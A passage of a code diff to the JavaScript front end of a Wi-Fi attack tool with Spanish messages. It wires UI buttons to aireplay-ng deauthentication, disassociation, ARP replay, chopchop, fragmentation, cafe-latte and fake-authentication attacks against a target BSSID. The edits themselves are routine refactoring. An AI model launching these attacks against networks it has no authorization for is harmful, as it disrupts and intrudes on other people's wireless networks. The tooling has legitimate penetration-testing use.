     const mode = String(opts.mode || '');
     const bssid = String(opts.bssid || (typeof getSelectedBssid === 'function' ? getSelectedBssid() : '') || '').trim();
     const ch = Number(opts.channel || (typeof selectedChannel === 'function' ? selectedChannel() : 0) || 0) || 0;
@@ -6152,6 +6575,8 @@ _restorePersistedLogs();
     if (mode !== 'injection_test' && !bssid) { log('Selecciona un BSSID objetivo.', 'warn'); return false; }
     if (mode !== 'injection_test' && !validMac(bssid)) { log('BSSID inválido.', 'warn'); return false; }
     if (mode !== 'injection_test' && !ch) { log('Selecciona un canal objetivo.', 'warn'); return false; }
+    const atkId = `airplay_${mode}`;
+    if (!claimAttack(atkId)) return false;
     log(`>>> aireplay-ng ${mode} ${bssid || '(test)'} CH${ch || '?'}…`, 'warn');
     showProgress(true);
     setAttackRunning(true, `aireplay-ng ${mode}…`);
@@ -6160,63 +6585,64 @@ _restorePersistedLogs();
         mode, bssid: bssid || undefined, client: opts.client || undefined,
         count: opts.count, sourceMac: opts.sourceMac || undefined, channel: ch || undefined,
       });
-      if (r && r.output) log(r.output, 'ok');
+      if (r && r.output) logToolOutput('airplay', r.output, r && r.success ? 'ok' : 'info');
       if (r && r.message) log('[linux-airplay] ' + r.message, r && r.success ? 'ok' : 'warn');
       return !!(r && r.success);
     } catch (e) {
       log('[linux-airplay] ERROR: ' + e, 'error');
       return false;
     } finally {
+      if (currentAttackId === atkId) currentAttackId = null;
       setAttackRunning(false);
       showProgress(false);
     }
   };
 
   window.doDeauth = async function () {
-    const bssid = valOrEmpty($('deauth-bssid').value);
-    const client = valOrEmpty($('deauth-client').value) || undefined;
-    const cnt = valOrEmpty($('deauth-count').value) || '10';
+    const bssid = valOrEmpty($('deauth-bssid')?.value);
+    const client = valOrEmpty($('deauth-client')?.value) || undefined;
+    const cnt = valOrEmpty($('deauth-count')?.value) || '10';
     if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
     log(`Deauth Linux: AP=${bssid} client=${client || 'broadcast'} cnt=${cnt}`, 'warn');
     return window.linuxAirplay({ mode: 'deauth', bssid, client, count: parseInt(cnt, 10) || 10 });
   };
 
   window.doDisassoc = async function () {
-    const bssid = valOrEmpty($('deauth-bssid').value);
-    const client = valOrEmpty($('deauth-client').value) || undefined;
-    const cnt = valOrEmpty($('deauth-count').value) || '5';
+    const bssid = valOrEmpty($('deauth-bssid')?.value);
+    const client = valOrEmpty($('deauth-client')?.value) || undefined;
+    const cnt = valOrEmpty($('deauth-count')?.value) || '5';
     if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
     log(`Disassoc Linux: AP=${bssid} client=${client || 'broadcast'} cnt=${cnt}`, 'warn');
     return window.linuxAirplay({ mode: 'disassoc', bssid, client, count: parseInt(cnt, 10) || 5 });
   };
 
   window.doArpreply = async function () {
-    const bssid = valOrEmpty($('arpreply-bssid').value);
-    const mac = valOrEmpty($('arpreply-mac').value) || undefined;
+    const bssid = valOrEmpty($('arpreply-bssid')?.value);
+    const mac = valOrEmpty($('arpreply-mac')?.value) || undefined;
     if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
     log(`ARP Replay Linux: AP=${bssid} mac=${mac || 'interfaz'}`, 'warn');
     return window.linuxAirplay({ mode: 'arp_replay', bssid, sourceMac: mac });
   };
 
   window.doChopChop = async function () {
-    const bssid = valOrEmpty($('chopchop-bssid').value);
-    const srcMac = valOrEmpty($('chopchop-mac').value) || undefined;
+    const bssid = valOrEmpty($('chopchop-bssid')?.value);
+    const srcMac = valOrEmpty($('chopchop-mac')?.value) || undefined;
     if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
     log(`ChopChop Linux: AP=${bssid} src=${srcMac || 'interfaz'}`, 'warn');
     return window.linuxAirplay({ mode: 'chopchop', bssid, sourceMac: srcMac });
   };
 
   window.doFragment = async function () {
-    const bssid = valOrEmpty($('fragment-bssid').value);
-    const srcMac = valOrEmpty($('fragment-mac').value) || undefined;
+    const bssid = valOrEmpty($('fragment-bssid')?.value);
+    const srcMac = valOrEmpty($('fragment-mac')?.value) || undefined;
     if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
     log(`Fragment Linux: AP=${bssid} src=${srcMac || 'interfaz'}`, 'warn');
     return window.linuxAirplay({ mode: 'fragment', bssid, sourceMac: srcMac });
   };
 
   window.doCafeLatte = async function () {
-    const bssid = valOrEmpty($('latte-bssid').value);
-    const mac = valOrEmpty($('latte-mac').value) || undefined;
+    const bssid = valOrEmpty($('latte-bssid')?.value);
+    const mac = valOrEmpty($('latte-mac')?.value) || undefined;
     if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
     if (!mac) { log('Cafe-latte requiere el MAC del cliente objetivo.', 'warn'); return; }
     log(`Cafe-latte Linux: AP=${bssid} client=${mac}`, 'warn');
@@ -6224,8 +6650,8 @@ _restorePersistedLogs();
   };
 
   window.doFakeauth = async function () {
-    const bssid = valOrEmpty($('fakeauth-bssid').value);
-    const mac = valOrEmpty($('fakeauth-mac').value) || undefined;
+    const bssid = valOrEmpty($('fakeauth-bssid')?.value);
+    const mac = valOrEmpty($('fakeauth-mac')?.value) || undefined;
     if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
     if (!mac) { log('Fakeauth requiere la MAC origen.', 'warn'); return; }
     log(`Fakeauth Linux: AP=${bssid} mac=${mac}`, 'warn');
@@ -6258,16 +6684,16 @@ _restorePersistedLogs();
   };
 
   window.doAirodumpScan = async function () {
-    const chRaw = valOrEmpty($('airodump-chan').value);
+    const chRaw = valOrEmpty($('airodump-chan')?.value);
     const ch = chRaw ? parseInt(chRaw, 10) : 0;
-    const dur = valOrEmpty($('airodump-dur').value) ? parseInt($('airodump-dur').value, 10) : 60;
+    const dur = valOrEmpty($('airodump-dur')?.value) ? parseInt($('airodump-dur')?.value, 10) : 60;
     log(`airodump Linux: ch=${ch || 'todos'} dur=${dur}s`, 'info');
     if (!claimAttack('airodump_scan')) return false;
     showProgress(true);
     updateProgress(10, 'Escaneando clientes (Linux/airodump-ng)…');
     try {
       const r = await window.__invoke('linux_clients_scan', { channel: ch || 0, seconds: dur });
-      if (r && r.output) log(r.output, 'ok');
+      if (r && r.output) logToolOutput('airodump', r.output, 'info');
       if (r && r.message) log('[linux] ' + r.message, r.success ? 'ok' : 'warn');
       const clients = (r && r.clients) || [];
       if (clients.length) {
@@ -6432,3 +6858,5 @@ _restorePersistedLogs();
     if (typeof window.renderTargetBar === 'function') window.renderTargetBar();
   };
 })();
+
+
